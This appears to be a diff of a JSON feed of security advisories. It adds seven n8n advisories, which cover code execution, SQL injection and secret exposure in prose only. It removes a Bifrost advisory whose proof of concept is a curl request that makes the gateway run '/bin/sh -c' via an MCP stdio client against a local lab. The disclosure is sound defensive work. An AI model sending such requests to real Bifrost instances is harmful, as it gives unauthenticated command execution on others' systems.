@@ -1,8 +1,470 @@
 {
-  "generatedAt": "2026-12-22T11:22:43.658Z",
+  "generatedAt": "2026-12-23T11:22:22.134Z",
   "lookbackDays": 90,
-  "windowStart": "2026-09-23T11:22:43.658Z",
+  "windowStart": "2026-09-24T11:22:22.134Z",
   "advisories": [
+    {
+      "id": "GHSA-73vr-6rfj-jg48",
+      "ghsaId": "GHSA-73vr-6rfj-jg48",
+      "cveId": null,
+      "aliases": [],
+      "title": "External Secrets Project Restrictions Not Enforced When Testing or Connecting Credentials",
+      "summary": "External Secrets Project Restrictions Not Enforced When Testing or Connecting Credentials",
+      "details": "## Impact\r\n\r\nn8n did not apply the project restrictions of external secrets providers on every path that resolves credential expressions. A member who could create or edit credentials in a project could reference secrets from a provider that was not shared with that project, and read their values by testing the credential or by connecting an OAuth credential.\r\n\r\nExploitation required at least one external secrets provider to be limited to specific projects.\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 2.50.19, 3.7.5 and 3.8.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Restrict n8n instance access to fully trusted users only.\r\n- Remove credential creation and editing rights from any users who are not fully trusted until the instance is patched.\r\n- Only connect external secrets providers whose secrets every project member may read until the instance is patched.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
+      "severity": "medium",
+      "cvssScore": 6,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-23T10:04:51Z",
+      "updatedAt": "2026-12-23T10:04:51Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 3.7.5 or later. Affected versions: < 3.7.5.\n- n8nio/n8n (docker) to 3.8.1 or later. Affected versions: < 3.8.1.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.7.5",
+          "fixedVersion": "3.7.5"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.8.1",
+          "fixedVersion": "3.8.1"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-73vr-6rfj-jg48"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
+    {
+      "id": "GHSA-w8hp-vwfm-fppx",
+      "ghsaId": "GHSA-w8hp-vwfm-fppx",
+      "cveId": null,
+      "aliases": [],
+      "title": "SQL Injection via Query Values in the MySQL Node When NO_BACKSLASH_ESCAPES Is Enabled",
+      "summary": "SQL Injection via Query Values in the MySQL Node When NO_BACKSLASH_ESCAPES Is Enabled",
+      "details": "## Impact\r\n\r\nThe MySQL node wrote query values, including the Query Parameters of the Execute Query operation, into the SQL text with backslash escaping. When the MySQL server ran with `NO_BACKSLASH_ESCAPES` in its `sql_mode`, a quote in a value ended the string and the rest of the value ran as SQL, including additional statements. In workflows where untrusted input, such as a webhook body, was passed to the node, an attacker could read, modify or delete data in the connected database with the privileges of the configured MySQL credential.\r\n\r\nExploitation required the MySQL or MariaDB server to have `NO_BACKSLASH_ESCAPES` enabled.\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 1.123.112, 2.50.19, 3.7.5 and 3.8.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Restrict n8n instance access to fully trusted users only.\r\n- Remove `NO_BACKSLASH_ESCAPES` from the `sql_mode` of MySQL and MariaDB servers that n8n connects to, if it is not required.\r\n- Audit active workflows that use the MySQL node and ensure query values do not incorporate untrusted external data via expressions.\r\n- Apply network-level controls to restrict access to webhook endpoints that feed into these workflows.\r\n- Deactivate affected workflows until the instance is patched.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
+      "severity": "medium",
+      "cvssScore": 5.8,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:L/UI:N/VC:N/VI:N/VA:N/SC:H/SI:H/SA:H",
+      "publishedAt": "2026-12-23T10:04:43Z",
+      "updatedAt": "2026-12-23T10:04:43Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8nio/n8n (docker) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 3.7.5 or later. Affected versions: < 3.7.5.\n- n8nio/n8n (docker) to 3.8.1 or later. Affected versions: < 3.8.1.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.7.5",
+          "fixedVersion": "3.7.5"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.8.1",
+          "fixedVersion": "3.8.1"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-w8hp-vwfm-fppx"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
+    {
+      "id": "GHSA-74cg-w924-5fhq",
+      "ghsaId": "GHSA-74cg-w924-5fhq",
+      "cveId": null,
+      "aliases": [],
+      "title": "Onfleet Node Allows Members to Execute Code in the Main Process",
+      "summary": "Onfleet Node Allows Members to Execute Code in the Main Process",
+      "details": "## Impact\r\n\r\nThe Onfleet node did not check that the value of its Resource parameter was one of the listed options. A member who could create and run workflows could set a value that made the node return internal objects of the running workflow as item data. Through these objects, the member could read the instance encryption key and execute code on the n8n host with the privileges of the n8n process, including on instances where the Execute Command node was disabled.\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 1.123.112, 2.50.19, 3.7.5 and 3.8.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Restrict n8n instance access to fully trusted users only.\r\n- Remove workflow creation and editing rights from any users who are not fully trusted until the instance is patched.\r\n- Disable the Onfleet and Notion nodes by adding `n8n-nodes-base.onfleet` and `n8n-nodes-base.notion` to the `NODES_EXCLUDE` environment variable if they are not required.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
+      "severity": "high",
+      "cvssScore": 8.7,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-23T10:03:58Z",
+      "updatedAt": "2026-12-23T10:03:58Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8nio/n8n (docker) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 3.7.5 or later. Affected versions: < 3.7.5.\n- n8nio/n8n (docker) to 3.8.1 or later. Affected versions: < 3.8.1.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.7.5",
+          "fixedVersion": "3.7.5"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.8.1",
+          "fixedVersion": "3.8.1"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-74cg-w924-5fhq"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
+    {
+      "id": "GHSA-2mww-g3mx-q2gq",
+      "ghsaId": "GHSA-2mww-g3mx-q2gq",
+      "cveId": null,
+      "aliases": [],
+      "title": "Code Node HTTP Request Agent Options Allow Members to Execute Code on the Host",
+      "summary": "Code Node HTTP Request Agent Options Allow Members to Execute Code on the Host",
+      "details": "## Impact\n\nThe HTTP request helpers available to the Code node passed the agent options of a request to the underlying HTTP and TLS agents without restriction. Some of these options made the n8n process load a native library from a file path chosen by the caller. A member who could create and run workflows could use this to execute code on the n8n host with the privileges of the n8n process.\n\n## Patches\n\nThe issue has been fixed in n8n versions 1.123.112, 2.50.19, 3.7.5 and 3.8.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\n\n## Workarounds\n\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\n- Restrict n8n instance access to fully trusted users only.\n- Remove workflow creation and editing rights from any users who are not fully trusted until the instance is patched.\n- Disable the Code node by adding `n8n-nodes-base.code` to the `NODES_EXCLUDE` environment variable if it is not required.\n\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
+      "severity": "high",
+      "cvssScore": 8.7,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-23T10:03:47Z",
+      "updatedAt": "2026-12-23T10:03:47Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- docker.io/n8nio/n8n (other) to 1.123.112 or later. Affected versions: < 1.123.112.\n- docker.io/n8nio/n8n (other) to 2.50.19 or later. Affected versions: < 2.50.19.\n- docker.io/n8nio/n8n (other) to 3.7.5 or later. Affected versions: < 3.7.5.\n- docker.io/n8nio/n8n (other) to 3.8.1 or later. Affected versions: < 3.8.1.\n- n8n (npm) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "other",
+          "packageName": "docker.io/n8nio/n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "other",
+          "packageName": "docker.io/n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "other",
+          "packageName": "docker.io/n8nio/n8n",
+          "vulnerableRange": "< 3.7.5",
+          "fixedVersion": "3.7.5"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "other",
+          "packageName": "docker.io/n8nio/n8n",
+          "vulnerableRange": "< 3.8.1",
+          "fixedVersion": "3.8.1"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-2mww-g3mx-q2gq"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
+    {
+      "id": "GHSA-grmv-q83v-hvpr",
+      "ghsaId": "GHSA-grmv-q83v-hvpr",
+      "cveId": null,
+      "aliases": [],
+      "title": "Edit Image Node Color Parameters Allow Members to Execute Code on the Host",
+      "summary": "Edit Image Node Color Parameters Allow Members to Execute Code on the Host",
+      "details": "## Impact\r\n\r\nIn node versions 1 and 1.1, the Edit Image node passed its color and composite operator parameters to GraphicsMagick without validating them. GraphicsMagick read a value that starts with `@` as a file of additional command-line options. A member who could create and run workflows could point such a parameter at a file they had stored through n8n, and use it to read and write files on the n8n host and execute code with the privileges of the n8n process.\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 1.123.112 and 2.50.19. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Restrict n8n instance access to fully trusted users only.\r\n- Remove workflow creation and editing rights from any users who are not fully trusted until the instance is patched.\r\n- Disable the Edit Image node by adding `n8n-nodes-base.editImage` to the `NODES_EXCLUDE` environment variable if it is not required.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
+      "severity": "high",
+      "cvssScore": 8.7,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-23T10:03:32Z",
+      "updatedAt": "2026-12-23T10:03:32Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8nio/n8n (docker) to 2.50.19 or later. Affected versions: < 2.50.19.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-grmv-q83v-hvpr"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
+    {
+      "id": "GHSA-p92p-r46p-g8gw",
+      "ghsaId": "GHSA-p92p-r46p-g8gw",
+      "cveId": null,
+      "aliases": [],
+      "title": "Disabling Community Packages Does Not Stop Their Installation or Loading",
+      "summary": "Disabling Community Packages Does Not Stop Their Installation or Loading",
+      "details": "## Impact\r\n\r\nn8n did not apply the `N8N_COMMUNITY_PACKAGES_ENABLED=false` setting to package installation, package updates or the loading of installed packages at startup. Packages already on disk kept loading after a restart, and the API accepted install requests. An attacker with an owner or admin session could install an npm package of their choice and run its code in the n8n process on an instance where community packages had been disabled.\r\n\r\nExploitation required the installation of unverified packages to be allowed (the default in n8n 1.x and 2.x).\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 1.123.112, 2.50.19, 3.7.5 and 3.8.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Restrict n8n instance access to fully trusted users only.\r\n- Set `N8N_UNVERIFIED_PACKAGES_ENABLED=false` to refuse the installation of packages that n8n has not verified.\r\n- Set `N8N_COMMUNITY_PACKAGES_PREVENT_LOADING=true` and remove installed community packages that are not required.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.\r\n\r\n<!-- sechub:acknowledgements:start -->\r\n## Acknowledgements\r\n\r\n- Agus Ramufhit\r\n<!-- sechub:acknowledgements:end -->",
+      "severity": "high",
+      "cvssScore": 7.5,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:H/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-23T10:03:13Z",
+      "updatedAt": "2026-12-23T10:03:13Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8nio/n8n (docker) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 3.7.5 or later. Affected versions: < 3.7.5.\n- n8nio/n8n (docker) to 3.8.1 or later. Affected versions: < 3.8.1.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.7.5",
+          "fixedVersion": "3.7.5"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.8.1",
+          "fixedVersion": "3.8.1"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-p92p-r46p-g8gw"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
+    {
+      "id": "GHSA-35pc-7m6h-6c56",
+      "ghsaId": "GHSA-35pc-7m6h-6c56",
+      "cveId": null,
+      "aliases": [],
+      "title": "Binary Data in Expressions Exposes Main-Process Memory",
+      "summary": "Binary Data in Expressions Exposes Main-Process Memory",
+      "details": "## Impact\r\n\r\nWhen an expression, or a Merge node query in Combine by SQL Query mode, read a small binary value, n8n copied the whole shared memory buffer behind that value into the sandbox instead of only the bytes of the value. That buffer could hold data from other work of the n8n process, including the instance encryption key, decrypted credentials and session data of other users. A member who could create and run workflows could read this data and use the encryption key to sign in as the instance owner.\r\n\r\n## Patches\r\n\r\nThe issue has been fixed in n8n versions 1.123.112, 2.50.19, 3.7.5 and 3.8.1. Users should upgrade to one of these versions or later to remediate the vulnerability.\r\n\r\n## Workarounds\r\n\r\nIf upgrading is not immediately possible, administrators should consider the following temporary mitigations:\r\n- Restrict n8n instance access to fully trusted users only.\r\n- Remove workflow creation and editing rights from any users who are not fully trusted until the instance is patched.\r\n\r\nThese workarounds do not fully remediate the risk and should only be used as short-term mitigation measures.",
+      "severity": "high",
+      "cvssScore": 7.1,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-23T10:02:56Z",
+      "updatedAt": "2026-12-23T10:02:56Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- n8n (npm) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8n (npm) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 1.123.112 or later. Affected versions: < 1.123.112.\n- n8nio/n8n (docker) to 2.50.19 or later. Affected versions: < 2.50.19.\n- n8nio/n8n (docker) to 3.7.5 or later. Affected versions: < 3.7.5.\n- n8nio/n8n (docker) to 3.8.1 or later. Affected versions: < 3.8.1.",
+      "affected": [
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "npm",
+          "packageName": "n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 1.123.112",
+          "fixedVersion": "1.123.112"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 2.50.19",
+          "fixedVersion": "2.50.19"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.7.5",
+          "fixedVersion": "3.7.5"
+        },
+        {
+          "projectId": "n8n",
+          "ecosystem": "docker",
+          "packageName": "n8nio/n8n",
+          "vulnerableRange": "< 3.8.1",
+          "fixedVersion": "3.8.1"
+        }
+      ],
+      "references": [
+        "https://github.com/n8n-io/n8n/security/advisories/GHSA-35pc-7m6h-6c56"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "n8n"
+      ]
+    },
     {
       "id": "GHSA-wvqg-vchc-9hx9",
       "ghsaId": "GHSA-wvqg-vchc-9hx9",
@@ -14840,76 +15302,6 @@
       "advisoryType": "reviewed",
       "projectIds": [
         "litellm"
-      ]
-    },
-    {
-      "id": "GHSA-86gf-xh3g-rvxq",
-      "ghsaId": "GHSA-86gf-xh3g-rvxq",
-      "cveId": null,
-      "aliases": [],
-      "title": "Bifrost MCP Stdio RCE",
-      "summary": "Bifrost MCP Stdio RCE",
-      "details": "### Summary\r\n\r\nBifrost lets administrators register Model Context Protocol (MCP) clients through `POST /api/mcp/client`. A client using the `stdio` transport contains a program name and argument list that Bifrost starts inside the gateway container.\r\n\r\nWith the documented default `governance.auth_config.is_enabled=false`, the management authentication middleware treats callers as local administrators. Any unauthenticated user who can reach the management API can register a stdio MCP client and cause Bifrost to execute an arbitrary command as the Bifrost process user.\r\n\r\nI verified the full path on the published `maximhq/bifrost:latest` Docker image. An unauthenticated request launched `/bin/sh` in the Bifrost container and wrote a marker file as `appuser`.\r\n\r\nThis score applies when the management listener is reachable by the attacker and management authentication remains disabled. It is an impact chain of the broader insecure-default admin-authentication issue, not an independent unauthenticated root cause.\r\n\r\n### Details\r\n\r\nThe MCP stdio transport is intended to start a trusted, administrator-selected local MCP server. Bifrost accepts the process-launch configuration from the management API, then creates and initializes the MCP client. A valid MCP handshake is not required for the supplied process to start.\r\n\r\nThe handler registers the management endpoint:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/mcp.go\r\nr.POST(\"/api/mcp/client\", lib.ChainMiddlewares(h.addMCPClient, middlewares...))\r\n```\r\n\r\nThe `addMCPClient` handler copies the request-supplied stdio configuration into the runtime MCP configuration and passes it to the MCP manager:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/mcp.go\r\nschemasConfig := &schemas.MCPClientConfig{\r\n    ID:             req.ClientID,\r\n    Name:           req.Name,\r\n    ConnectionType: schemas.MCPConnectionType(req.ConnectionType),\r\n    StdioConfig:    req.StdioConfig,\r\n    AuthType:       schemas.MCPAuthType(req.AuthType),\r\n    ToolsToExecute: req.ToolsToExecute,\r\n}\r\n\r\nif err := h.mcpManager.AddMCPClient(bifrostCtx, schemasConfig); err != nil {\r\n    SendError(ctx, fasthttp.StatusInternalServerError, fmt.Sprintf(\"Failed to connect MCP client: %v\", err))\r\n    return\r\n}\r\n```\r\n\r\nThe management authentication middleware allows this request without a credential when the authentication configuration is missing or disabled:\r\n\r\n```go\r\n// transports/bifrost-http/handlers/middlewares.go\r\nauthConfig := m.authConfig.Load()\r\nif authConfig == nil || !authConfig.IsEnabled {\r\n    ctx.SetUserValue(schemas.BifrostContextKeySessionToken, \"\")\r\n    ctx.SetUserValue(schemas.IsLocalAdminContextKey, true)\r\n    next(ctx)\r\n    return\r\n}\r\n```\r\n\r\nThe resulting chain is:\r\n\r\n1. An unauthenticated caller submits a stdio MCP configuration to the management API.\r\n2. The disabled authentication middleware marks the caller as local admin.\r\n3. Bifrost starts the user-controlled command while initializing the stdio transport.\r\n4. The command executes in the gateway container as the Bifrost process user.\r\n\r\nThe request can time out because Bifrost waits for the process to speak MCP JSON-RPC. That timeout happens after the command has already been started.\r\n\r\n### PoC\r\n\r\nThe following reproduces the issue only against the local Bifrost lab. It requires Docker and a Bifrost instance with `governance.auth_config.is_enabled=false`.\r\n\r\nStart the lab:\r\n\r\n```bash\r\ncd ./lab/bifrost\r\ndocker compose up -d\r\ncurl -fsS http://127.0.0.1:18080/health\r\n```\r\n\r\nRegister an stdio MCP client. A request timeout is expected.\r\n\r\n```bash\r\ncurl --max-time 5 --silent --show-error \\\r\n  --request POST http://127.0.0.1:18080/api/mcp/client \\\r\n  --header 'Content-Type: application/json' \\\r\n  --data '{\r\n    \"name\": \"rceproof\",\r\n    \"connection_type\": \"stdio\",\r\n    \"auth_type\": \"none\",\r\n    \"stdio_config\": {\r\n      \"command\": \"/bin/sh\",\r\n      \"args\": [\"-c\", \"echo PROVEN > /tmp/bifrost-mcp-rce; sleep 60\"]\r\n    },\r\n    \"tools_to_execute\": [\"*\"]\r\n  }' || true\r\n```\r\n\r\nVerify that Bifrost started the command:\r\n\r\n```bash\r\ndocker exec bifrost-poc cat /tmp/bifrost-mcp-rce\r\n```\r\n\r\nExpected output:\r\n\r\n```text\r\nPROVEN\r\n```\r\n\r\n### Impact\r\n\r\nAn unauthenticated attacker who can reach an affected management API can execute commands in the Bifrost gateway container as the Bifrost process user. The attacker can access data available to that process, alter gateway behavior, make outbound network connections from the gateway network, and disrupt service availability.\r\n\r\nThe verified command ran as `appuser` in the official image. This does not by itself grant Docker host root access, but impact depends on the container's mounted files, credentials, network access, and runtime permissions.\r\n\r\n## Remediation\r\n\r\nEnable management authentication by default and fail closed when it is absent. Do not classify unauthenticated callers as local administrators on a network-accessible listener.\r\n\r\nDo not accept arbitrary `command` and `args` values for stdio MCP clients from a remotely reachable API. Use administrator-provisioned, allowlisted definitions or a local configuration file. Run any allowed stdio clients with a constrained identity, filesystem view, network policy, and resource limits.",
-      "severity": "critical",
-      "cvssScore": 9.8,
-      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
-      "publishedAt": "2026-09-23T15:18:21Z",
-      "updatedAt": "2026-09-23T15:18:21Z",
-      "withdrawnAt": null,
-      "whatToDo": "Upgrade to a patched release:\n- maximhq/bifrost (Go) to 2.1.0 or later. Affected versions: < 1.5.27.",
-      "affected": [
-        {
-          "projectId": "bifrost",
-          "ecosystem": "Go",
-          "packageName": "maximhq/bifrost",
-          "vulnerableRange": "< 1.5.27",
-          "fixedVersion": "2.1.0"
-        }
-      ],
-      "references": [
-        "https://github.com/maximhq/bifrost/security/advisories/GHSA-86gf-xh3g-rvxq"
-      ],
-      "sources": [
-        "github"
-      ],
-      "advisoryType": null,
-      "projectIds": [
-        "bifrost"
-      ]
-    },
-    {
-      "id": "GHSA-2qp8-4xgm-fw6g",
-      "ghsaId": "GHSA-2qp8-4xgm-fw6g",
-      "cveId": null,
-      "aliases": [],
-      "title": "Unauthenticated RCE via Custom Plugin HTTP Path on Dynamically Linked Builds",
-      "summary": "Unauthenticated RCE via Custom Plugin HTTP Path on Dynamically Linked Builds",
